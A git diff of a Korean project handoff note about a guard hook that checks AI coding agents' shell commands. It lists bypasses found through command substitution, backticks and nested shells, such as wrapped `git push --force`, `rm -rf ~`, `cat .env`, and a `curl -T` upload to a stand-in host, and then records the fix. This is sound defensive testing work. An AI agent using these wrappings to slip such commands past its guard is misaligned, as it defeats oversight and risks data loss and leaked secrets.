@@ -73,46 +73,18 @@
 
 ## Start Here
 
-1. **다음 작업: 가드 검사 × 감싸기 형태 행렬 (계획만, 아직 시작 안 함, 2026-12-11 사용자 결정)**
-   - 왜: 가드는 따옴표·명령 치환 처리를 검사마다 따로 정합니다(deploy만 첫 단계에 `dropProse(c, true, n.ps)`). 그래서 같은 감싸기 형태를 어떤 검사는 잡고 어떤 검사는 놓쳐, 구멍을 하나씩 발견하고 덧대는 일이 반복됐습니다.
-     - 지금 확인된 구멍: `echo "$(git push --force)"`, `echo "$(rm -rf ~)"`, `echo "$(cat .env)"`, `echo "$(curl -T a.txt https://x.example)"`가 모두 허용됩니다. `"$(...)"`는 deploy 검사만 봅니다. README의 막지 못하는 경우 목록에 적어 두었습니다.
-     - 더 확인된 구멍(agy 리뷰, 2026-12-11 대조 완료): `x=$(git push --force)`(`commandWords`가 여러 단어 치환 사이에 ` ; `를 넣어 명령이 끊김, 1.12.3 수정이 `x=$(npm publish)`만 고침), `git commit -m "$(cat .env)"`(`glueQuoted` 탓; `bash -c '...'`로 감싸면 `ask secret-read`라 판정이 비대칭), ``echo "`git push --force`"``.
-     - 1.12.3 deploy 수정 때 다른 검사를 함께 찾지 않았고, 첫 수정의 회귀 3개는 퍼저 입력에 이런 형태가 없어 판정 비교(0건 차이)로 잡히지 않았습니다.
-   - 1단계 (가드 코드는 바꾸지 않음, 토큰 없음): 검사 × 감싸기 형태 행렬 테스트를 만들고 결과를 표 하나로 출력합니다.
-     - 검사: 공통 검사 전부(`git-risky`, `sed-inplace`, `ps-write`, `root-delete`, `bulk-overwrite`, `secret-read`, `external-upload`, `harness-self`)와 분야 검사(`deploy`, `db-destructive`, `unity-file`, `office-overwrite`, `data-overwrite`, `office-binary`, `unity-scene-change`), `outside-project-write`는 `on`으로 켠 상태 기준.
-     - 감싸기 형태: 그냥 실행, `$(...)`, `"$(...)"`, 백틱, `x=$(...)`, `X=$(date) cmd`, `bash -c "..."`, `powershell -Command "..."`, `;`·`&&` 연결, PowerShell `( )`·`"$(...)"`, 출력만 하는 `echo cmd`(허용이어야 함), 플래그 값 안의 치환(`-m "$(...)"`), 여러 단어 대입 치환(`x=$(git push --force)`), 프로세스 치환(`<(...)`), 이중 감싸기(`bash -c 'echo "$(...)"'`), PowerShell `& $(...)`.
-     - 행렬 입력을 퍼저(`tests/guard-fuzz.js`) 입력에도 넣어, 다음 수정의 `decide()` 판정 비교가 이 형태들을 실제로 검사하게 합니다.
-   - 2단계 (표를 보고 사용자 결정):
-     - (A) 구조적 수정 (agy 추천은 최소 범위 A: 정규식 전면 개편 대신 `shell.js`의 `scan`/`scriptParts` 계층에서 `$(...)`·백틱 안을 하위 스크립트처럼 꺼내 검사하고 `commandWords` 버그만 고침): 명령 치환을 `shell.js`의 정규화(`normalize`/`clean`)에서 별도 명령으로 꺼내 모든 검사가 같은 입력을 보게 하고, deploy만의 `dropProse(c, true, n.ps)` 예외를 없앱니다. 검증: 행렬 전체, guard-hook, 퍼저 판정 비교에서 바뀐 판정을 모두 검토, Codex 리뷰.
-     - (B) 한계로 받아들이기: 가드는 협조적인 AI의 흔한 사고를 막는 안전벨트라 일부러 감싼 우회는 범위 밖입니다. README의 한계 목록만 표에 맞게 정리합니다.
-   - 완료 기준: 행렬표가 곧 완료 기준입니다. (A)는 표의 모든 칸이 기대 판정과 같고, guard-hook 전체 통과, 퍼저 판정 비교에서 바뀐 판정을 모두 검토해 새 오탐 0건이면 끝, (B)는 README 한계 목록이 표와 맞으면 끝입니다. 표에 없는 형태가 나중에 나오면 새 계획을 세우지 않고 행렬에 한 줄을 더해 통과시키면 끝입니다.
-   - 하지 말 것: 검사 하나씩 따로 덧대기.
-   - 작업 순서 (agy 지적 전체, 2026-12-11 계획 확정, 아직 시작 안 함; 시간은 추정):
-     1. 행렬 테스트와 퍼저 입력 추가 (세션 1번 미만, 토큰 없음, 가드 동작 변화 없음).
-     2. 표를 보고 A/B 결정 (사용자). A면 최소 범위 A로 `shell.js` 치환 처리 통합 (세션 1~2번). 바뀐 판정 수가 가장 큰 변수입니다.
-     3. 같은 작업에 `PS_WRITE`·`dbWipe`의 `quotedParts()` 정리를 포함 (같은 전처리 문제).
-     4. Codex 리뷰, ps1 테스트(사용자), README 한계 목록을 표에 맞게 정리, 릴리스.
-     5. `tests/behavior/run.js`가 transcript를 남기도록 수정 (30분 안팎, 확인에 행동 평가 1회).
-     6. agy 행동 평가 틀(CLI 일관성 점수)은 범위와 사용량을 따로 정한 뒤에 합니다 (사용자 결정).
-   - **1단계 결과 (2026-12-11, `tests/guard-matrix.test.js`, 다음은 2단계 A/B 사용자 결정):**
-     - 기본 명령은 퍼저 스펙 group1~3의 fire 명령을 재사용합니다. 표 전체와 예시는 `_claude/2026-12-11_guard-matrix/data/2026-12-11_matrix-before.txt`(로컬), 다시 보기: `node tests/guard-matrix.test.js --verbose`.
-     - 잘 잡는 형태: `&&` 연결, `X=$(date) cmd`(root-delete 제외), `bash -c '...'`, PowerShell `-Command`·`;` 연결. deploy는 `x=$()` 3건 말고 모두 OK.
-     - 놓치는 형태: `"$()"`, 백틱, `x=$()`, `-m "$()"`, `bash -c 'echo "$()"'`, PowerShell `"$()"`는 거의 모든 검사에서 놓칩니다. 덮어쓰기·업로드 검사(`external-upload`, `data-overwrite`, `office-overwrite`, `bulk-overwrite`, `outside-project-write`)는 `$()`, `<()`, PowerShell `$x=$()`·`( )`까지 놓칩니다.
-     - FP 열 `echo c`(`echo git push --force` 등이 ask): deploy만 출력 전용 명령을 허용하고 다른 검사는 묻습니다. 이것을 오탐으로 볼지는 사용자 결정입니다(묻는 쪽이 안전하지만 일관성은 없음).
-     - 합계 954칸 불일치. 1단계라 `--strict` 없이 exit 0, CI에는 아직 넣지 않았습니다.
-   - **시작 지점 (1단계):**
-     - 새 파일 `tests/guard-matrix.test.js`를 만듭니다(행렬 출력은 기존 `harness/guard-hook.test.js`와 성격이 달라 분리). 실행: `node tests/guard-matrix.test.js`.
-     - 판정은 `require('../harness/guard/decide.js').decide({ tool_name, tool_input: { command }, cwd }, 'claude', { blocks: [...], on: [...] })`로 얻습니다. 반환값 `[decision, message, rule]` 또는 `null`(허용).
-     - 기대 판정 규칙: 감싼 형태는 그냥 실행했을 때와 같은 rule이어야 합니다. `echo cmd`처럼 출력만 하는 형태와 작은따옴표 안 텍스트는 허용이어야 합니다.
-     - 출력: 검사(행) × 감싸기 형태(열) 표, 칸마다 OK/MISS/FP. 1단계에서는 표만 찍고 exit 0으로 끝냅니다(지금은 MISS가 있어 실패로 하면 CI가 깨짐). 2단계 A를 마치면 MISS·FP가 있을 때 exit 1로 바꾸고 `.github/workflows/test.yml`의 node 테스트 줄에 추가합니다.
-     - 같은 입력을 `tests/guard-fuzz.js` 스펙에도 넣습니다(기존 group 구조를 따름).
-     - 판정 전후 비교: `node _claude/2026-12-09_guard-split/scripts/snapshot.js <out.jsonl>`(이 PC 로컬 파일, git에 없음). 수정 전후 두 번 찍어 줄 단위로 비교합니다. 없으면 퍼저 입력 전체에 `decide()`를 돌려 JSON 줄로 저장하는 스크립트를 다시 만듭니다.
-     - 참고 자료: agy 보고서와 점수표 `_claude/archive/2026-12-11_agy-review/`(로컬).
+1. **가드 검사 × 감싸기 형태 행렬: 완료 (2026-12-11, 1.13.0 릴리스 준비 중)**
+   - 사용자 결정: 옵션 A(구조적 수정). 출력만 하는 `echo git push --force`는 계속 묻습니다(행렬에서 제외).
+   - 바꾼 것: `harness/guard/shell.js`의 `substitutions()`가 `$(...)`, `<(...)`, `>(...)`, `( )`, 백틱(PowerShell 제외) 안의 명령을 꺼내고, `clean()`·`inner()`가 별도 명령으로 붙입니다. 작은따옴표·이스케이프(bash `\`, PowerShell 백틱)·heredoc 본문은 글자로 둡니다. 1.12.3의 개별 예외(`commandWords` 대입 유지, deploy 전용 `dropProse`)는 되돌렸습니다. `PS_WRITE`는 따옴표 안 `|`·`;`를 연산자로 보지 않고, `dbWipe`는 DB 클라이언트와 같은 파이프라인의 SQL만 봅니다(`|` 뒤 줄바꿈은 이어짐).
+   - 확인: `tests/guard-matrix.test.js` 불일치 954 → 0(이제 불일치가 있으면 exit 1, CI에 추가), guard-hook 500, 퍼저 입력 14,827건 `decide()` 판정 0건 차이, 치환을 쓰는 정상 명령 24개 허용, 퍼저 group1~3, ps1 전체 exit 0(사용자), Codex 리뷰(P2·P3 고침, P1은 재현 안 돼 반영 안 함).
+   - 새 형태가 나오면: 새 계획 없이 `tests/guard-matrix.test.js`의 `FORMS`에 한 줄을 더하고 통과시킵니다.
+   - 상태 파일: `_claude/2026-12-11_guard-matrix/README.md`(로컬). agy 보고서: `_claude/archive/2026-12-11_agy-review/`.
+   - 남은 순서: 릴리스 1.13.0(PR → 태그 → zip Release), 그다음 `tests/behavior/run.js` transcript 저장, agy 행동 평가 틀(범위·사용량 사용자 결정).
    - 그 밖의 후보(사용자 결정):
      - 행동 평가 관찰(`old/`를 비었다고 잘못 말함)의 원인 찾기. 먼저 `tests/behavior/run.js`가 transcript를 남기도록 고쳐야 합니다.
      - 아래 3번 "나중에" 목록 가운데 하나.
      - 남은 분야 보강 후보(검사 없음): web의 적용된 migration 수정 금지, unity MCP 외부 도구 승인(가드 범위 확장이라 사용자 결정), office 결과 다시 열기 확인. 목록은 `_claude/archive/2026-12-10_block-coverage/README.md`에 있습니다.
-   - 작업은 브랜치 `PostRelease1123`(로컬, push 안 함)에 이어서 쌓습니다. 병합된 `PostRelease1122`(로컬·원격)는 아직 지우지 않았습니다.
+   - 작업은 브랜치 `PostRelease1123`에 이어서 쌓습니다. 병합된 `PostRelease1122`(로컬·원격)는 아직 지우지 않았습니다.
      - 1.12.3에 들어간 것: 회의 규칙 2줄(마무리 질문은 "끝에 묻지 않기"의 예외, 답하지 않은 질문은 열어 둠), 행동 시나리오 5개(합계 21개), deploy 치환 누락·`--dry-run` 예외 수정.
      - 확인: 2026-12-11 실제 실행에서 4개는 10/10, `basic-upload-asks-before-trying`은 3/3.
    - 행동 평가 비용: 50회 실행에 5시간 한도의 절반쯤이 들었습니다. 새 시나리오는 1회 먼저 돌리고, 반복은 stop 시나리오만 3~5회 합니다. 10회 반복은 미리 알리고 진행합니다.
